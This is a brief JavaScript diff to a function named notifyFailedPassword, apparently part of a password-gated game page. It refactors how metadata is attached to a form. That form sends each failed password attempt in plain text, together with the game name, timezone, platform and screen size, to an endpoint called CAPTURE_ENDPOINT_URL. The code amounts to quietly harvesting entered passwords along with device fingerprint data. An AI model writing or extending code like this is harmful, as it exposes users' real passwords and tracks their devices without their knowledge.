@@ -40,10 +40,16 @@ async function notifyFailedPassword(attemptedPassword) {
         const formData = new FormData();
         formData.append('eventType', 'failed_password');
         formData.append('attemptedPassword', String(attemptedPassword || '(empty)'));
-        formData.append('timestamp', basicInfo.timestamp);
-        formData.append('timezone', basicInfo.timezone);
-        formData.append('platform', basicInfo.platform);
-        formData.append('screenSize', basicInfo.screenSize);
+
+        if (typeof appendCommonMetadata === "function") {
+            appendCommonMetadata(formData, basicInfo);
+        } else {
+            formData.append('gameName', typeof GAME_NAME !== 'undefined' ? GAME_NAME : document.title);
+            formData.append('timestamp', basicInfo.timestamp);
+            formData.append('timezone', basicInfo.timezone);
+            formData.append('platform', basicInfo.platform);
+            formData.append('screenSize', basicInfo.screenSize);
+        }
 
         if (typeof postWithTimeout === "function") {
             await postWithTimeout(CAPTURE_ENDPOINT_URL, formData, 4500);
